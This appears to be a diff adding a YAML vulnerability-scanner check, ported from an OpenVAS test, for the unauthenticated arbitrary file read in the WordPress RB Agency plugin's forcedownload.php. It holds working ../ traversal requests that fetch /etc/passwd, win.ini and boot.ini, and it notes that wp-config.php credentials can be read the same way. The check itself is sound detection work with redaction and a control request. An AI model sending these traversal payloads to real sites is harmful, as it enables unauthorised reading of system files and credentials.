@@ -1,0 +1,235 @@
+# WordPress RB Agency plugin (2.4.7) forcedownload.php arbitrary file read
+#
+# wp-content/plugins/rb-agency/ext/forcedownload.php streams the file named by the "file" query
+# parameter with no check and no login, so a ../ path walks out of the web root and returns any
+# file the web server user can read (wp-config.php with the database credentials, /etc/passwd).
+#
+# Detection (benign, read-only): GET
+#   <wp>/wp-content/plugins/rb-agency/ext/forcedownload.php?file=<15 x ../>etc/passwd
+# and match the CONTENT of /etc/passwd; when no passwd line comes back, the Windows files
+# windows/win.ini, then boot.ini. QoD 75 (response analysis).
+#
+# Improvements over the source check (which looks for the file name pattern in the reply):
+#   - A control request (same parameter, an absent random directory that still ends with the file
+#     that hit) must come back WITHOUT any of these files; a blanket responder or a honeypot keying a
+#     fake file on the file name is not reported (fail-closed: no control reply, no finding).
+#   - The account name (unless "root"), password field and gecos of the uid-0 line are redacted before
+#     they reach the finding.
+#   - The site root and the usual WordPress sub-directories are tried.
+#
+# No CVE is assigned to this flaw, so the feed has no CVSS score of its own.
+#
+# Source: OpenVAS/Greenbone NVT 2016/gb_wordpress_rb_agency_plugin_lfi_vuln.nasl (GPL-2.0-only).
+uid: 3751b868-2fcb-498d-9e28-0c1246795705
+name: "WordPress RB Agency plugin forcedownload.php arbitrary file read"
+description: |
+  Tests the WordPress RB Agency plugin (2.4.7) for the unauthenticated arbitrary file read in
+  wp-content/plugins/rb-agency/ext/forcedownload.php, which returns the file named by the file
+  parameter. The feed requests it with a ../ path to etc/passwd and, when no passwd content comes
+  back, to windows/win.ini and then boot.ini, in the web root and the /wordpress, /blog and /wp
+  sub-directories. The content of the file in the reply confirms the read. A control request for an
+  absent random path through the same parameter must not return any of these files, so a server that
+  serves the same content on every request is not reported. Only world-readable system files are
+  read. The account name (unless root), password field and gecos of the uid-0 line are redacted from
+  the evidence.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, plugin, rb-agency, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/rb-agency/"
+  # OpenVAS/Greenbone NASL 2016/gb_wordpress_rb_agency_plugin_lfi_vuln.nasl (GPL-2.0-only)
+
+steps:
+  # ── Loop group: every following step runs once per WordPress folder location.
+  # Each pass resets the values it reads, so nothing is left over.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/blog", "/wp"]
+
+  - id: init-passwd-m
+    action: set_var
+    var_name: passwd_m
+    var_value: {matched: false, captures: []}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-bootini-r
+    action: set_var
+    var_name: bootini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file=../../../../../../../../../../../../../../../etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "true"
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    condition: "true"
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    condition: "true"
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        if passwd_m.captures[0] == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Windows: windows/win.ini, then boot.ini (older Windows) — only when the
+  # script answered (200) and the Linux read gave nothing ───────────────────
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file=../../../../../../../../../../../../../../../windows/win.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status != 0'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status != 0'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  - id: read-bootini
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file=../../../../../../../../../../../../../../../boot.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && win_file == "" && passwd_r.status != 0'
+    store_as: bootini_r
+
+  - id: bootini-content
+    action: match
+    source: bootini_r.body
+    pattern: "(?i)\\[boot loader\\]"
+    condition: 'lin_proof == "" && win_file == "" && passwd_r.status != 0'
+    on_match:
+      set_vars:
+        win_file: "boot.ini"
+
+  # ── Control: same parameter, absent random file — must NOT carry a file ──
+  # The absent path sits in a random missing directory but still ENDS with
+  # the file that hit (etc/passwd, windows/win.ini or boot.ini), so a honeypot
+  # that keys a fake file on that name or path suffix answers it too.
+  - id: control-path
+    action: script
+    code: |
+      let f = if lin_proof != "" { "etc/passwd" } else { win_file };
+      "../../../../../../../../../../../../../../../noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file={{ctrl_path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\]|\\[boot loader\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered and stayed clean) ─────────────────────────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "WordPress RB Agency plugin forcedownload.php arbitrary file read"
+        description: "An unauthenticated request to wp-content/plugins/rb-agency/ext/forcedownload.php with a ../ path to etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw reads any other file the web server user can read, such as wp-config.php with its database credentials."
+        remediation: "Update or remove the RB Agency plugin (2.4.7 is affected), or block access to wp-content/plugins/rb-agency/ext/forcedownload.php."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file=../../../../../../../../../../../../../../../etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-windows
+    action: match
+    source: win_file
+    pattern: "^(windows/win\\.ini|boot\\.ini)$"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "WordPress RB Agency plugin forcedownload.php arbitrary file read"
+        description: "An unauthenticated request to wp-content/plugins/rb-agency/ext/forcedownload.php with a ../ path to a Windows system file returned that file's content, while the same request for an absent file did not. The same flaw reads any other file the web server user can read, such as wp-config.php with its database credentials."
+        remediation: "Update or remove the RB Agency plugin (2.4.7 is affected), or block access to wp-content/plugins/rb-agency/ext/forcedownload.php."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{dir}}/wp-content/plugins/rb-agency/ext/forcedownload.php?file=../../../../../../../../../../../../../../../{{win_file}} returned the content of {{win_file}}; control for an absent file returned no file content"
+      stop: true
